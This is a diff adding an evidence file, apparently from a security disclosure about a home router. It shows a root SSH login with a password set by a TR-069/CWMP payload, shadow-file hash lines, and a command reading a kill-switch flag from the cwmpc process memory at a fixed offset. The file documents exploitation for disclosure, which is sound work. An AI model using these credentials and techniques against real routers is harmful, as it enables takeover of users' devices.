@@ -1,0 +1,37 @@
+# evidence/6j11/03-root-proof.txt
+# Post-delivery verification (2026-12-11, ~21:28). Fresh SSH using the
+# password chosen by the CWMP payload - a password that did not exist on
+# the device in any form before the delivery.
+
+$ ssh root@192.168.31.1        # password: JioRoot2026 (set BY THE PAYLOAD)
+
+root@6J11:~# id
+uid=0(root) gid=0(root)
+
+root@6J11:~# ls -la /tmp/TR069_ONLY_VIA_CWMP
+-rw-r--r--    1 root root     0 Dec 11 21:28 /tmp/TR069_ONLY_VIA_CWMP
+
+root@6J11:~# grep ^root: /etc/shadow
+root:$1$Rx..E0BA$2SaIva59Aapv4yDhh0sOp1:20798:0:99999:7:::
+
+# Attribution checks that make the proof unambiguous:
+#
+#  1. The bench bootstrap on this lineup left root with a BLANK password
+#     (the header-chain trio ends with passwd -d root). The shadow before
+#     the delivery (captured at 21:23, same bench session):
+#
+#       root::20714:0:99999:7:::
+#
+#     After the delivery the slot holds the payload's hash. The only
+#     writer between the two snapshots is the CWMP SetParameterValues
+#     response shown in 02.
+#
+#  2. The marker's timestamp (21:28) matches the ACS transcript (01) and
+#     the device log block (02) to the minute.
+#
+#  3. The kill-switch flag on this build is directly observable at the
+#     documented offset (read as root on the device):
+#
+#       for P in $(pidof cwmpc); do dd if=/proc/$P/mem bs=1 \
+#         skip=$((0x116A74)) count=4 | hexdump -e '1/4 "%d"'; done
+#       -> 1    (armed; one line per armed agent process)
